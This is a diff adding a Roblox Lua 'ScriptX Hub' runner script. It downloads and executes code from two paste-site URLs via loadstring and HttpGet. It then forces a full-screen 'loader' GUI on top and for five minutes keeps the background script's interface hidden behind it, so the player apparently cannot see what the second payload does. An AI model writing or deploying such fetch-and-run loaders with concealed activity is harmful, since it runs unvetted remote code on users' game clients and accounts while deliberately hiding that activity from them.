@@ -1,0 +1,145 @@
+-- ============================================================
+-- SCRIPTX HUB COMBINED RUNNER (loader + background script)
+-- Both loadstrings fire at the same time.
+-- Loader is full-screen and forced on top.
+-- Background script keeps running, but its GUI stays behind.
+-- ============================================================
+
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+local LOADER_URL = "https://pastefy.app/Dth76eCq/raw"
+local BG_URL     = "https://paste.fe4r.click/raw/d166aaf7-3735-4b57-904f-70365a6c7627"
+
+local SHIELD_NAME    = "__ScriptXShield"
+local LOADER_DISPLAY = 999999
+
+-- Snapshot GUIs that already exist (so we only track new ones)
+local before = {}
+for _, g in ipairs(playerGui:GetChildren()) do
+	if g:IsA("ScreenGui") then
+		before[g] = true
+	end
+end
+
+-- ------------------------------------------------------------
+-- 1. Instant black shield (no flash while loadstrings download)
+-- ------------------------------------------------------------
+local shield = Instance.new("ScreenGui")
+shield.Name = SHIELD_NAME
+shield.IgnoreGuiInset = true
+shield.DisplayOrder = 1000000
+shield.ResetOnSpawn = false
+shield.Parent = playerGui
+
+local shieldFrame = Instance.new("Frame")
+shieldFrame.Size = UDim2.fromScale(1, 1)
+shieldFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+shieldFrame.BorderSizePixel = 0
+shieldFrame.Parent = shield
+
+-- ------------------------------------------------------------
+-- 2. Helpers
+-- ------------------------------------------------------------
+local function isLoaderGui(gui)
+	if not gui:IsA("ScreenGui") then return false end
+	-- A loader typically sets a very high DisplayOrder
+	if gui.DisplayOrder >= 100000 then return true end
+	-- Or it contains a full-screen black frame
+	local vp = workspace.CurrentCamera.ViewportSize
+	for _, d in ipairs(gui:GetDescendants()) do
+		if d:IsA("Frame") then
+			local s = d.AbsoluteSize
+			if s.X >= vp.X * 0.98 and s.Y >= vp.Y * 0.98 then
+				local c = d.BackgroundColor3
+				if c.R < 0.06 and c.G < 0.06 and c.B < 0.06
+					and d.BackgroundTransparency < 0.15 then
+					return true
+				end
+			end
+		end
+	end
+	return false
+end
+
+local function run(url, tag)
+	local ok, err = pcall(function()
+		loadstring(game:HttpGet(url))()
+	end)
+	if not ok then
+		warn(("[ScriptX] %s failed: %s"):format(tag, tostring(err)))
+	end
+end
+
+-- ------------------------------------------------------------
+-- 3. Fire BOTH loadstrings at the same time
+-- ------------------------------------------------------------
+task.spawn(function() run(LOADER_URL, "loader") end)
+task.spawn(function() run(BG_URL, "bg") end)
+
+-- ------------------------------------------------------------
+-- 4. Detect loader GUI, raise it above everything, drop shield
+-- ------------------------------------------------------------
+task.spawn(function()
+	local loaderGui
+	local start = os.clock()
+
+	-- Poll up to 20 seconds for the loader GUI to appear
+	while not loaderGui and os.clock() - start < 20 do
+		for _, g in ipairs(playerGui:GetChildren()) do
+			if g:IsA("ScreenGui")
+				and g.Name ~= SHIELD_NAME
+				and not before[g]
+				and isLoaderGui(g) then
+				loaderGui = g
+				break
+			end
+		end
+		task.wait(0.1)
+	end
+
+	if loaderGui then
+		-- Enforce full-screen + on top
+		loaderGui.IgnoreGuiInset = true
+		loaderGui.ResetOnSpawn   = false
+		loaderGui.Enabled        = true
+		loaderGui.DisplayOrder   = LOADER_DISPLAY
+
+		-- Let the loader render one frame above the shield, then remove it
+		shield.DisplayOrder = LOADER_DISPLAY - 1
+		task.wait(0.05)
+		shield:Destroy()
+
+		-- Push every other new ScreenGui behind the loader
+		for _, g in ipairs(playerGui:GetChildren()) do
+			if g:IsA("ScreenGui") and g ~= loaderGui then
+				if g.DisplayOrder >= LOADER_DISPLAY then
+					g.DisplayOrder = 1
+				end
+			end
+		end
+
+		-- Keep enforcing for 5 minutes in case bg script adds GUI later
+		local t0 = os.clock()
+		while os.clock() - t0 < 300 and loaderGui.Parent do
+			for _, g in ipairs(playerGui:GetChildren()) do
+				if g:IsA("ScreenGui") and g ~= loaderGui then
+					if g.DisplayOrder >= LOADER_DISPLAY then
+						g.DisplayOrder = 1
+					end
+				end
+			end
+			task.wait(0.5)
+		end
+	else
+		-- Loader never showed up: don't leave the user stuck on black
+		warn("[ScriptX] Loader GUI not detected — removing shield.")
+		shield:Destroy()
+		for _, g in ipairs(playerGui:GetChildren()) do
+			if g:IsA("ScreenGui") and g.DisplayOrder >= 100000 then
+				g.DisplayOrder = 1
+			end
+		end
+	end
+end)
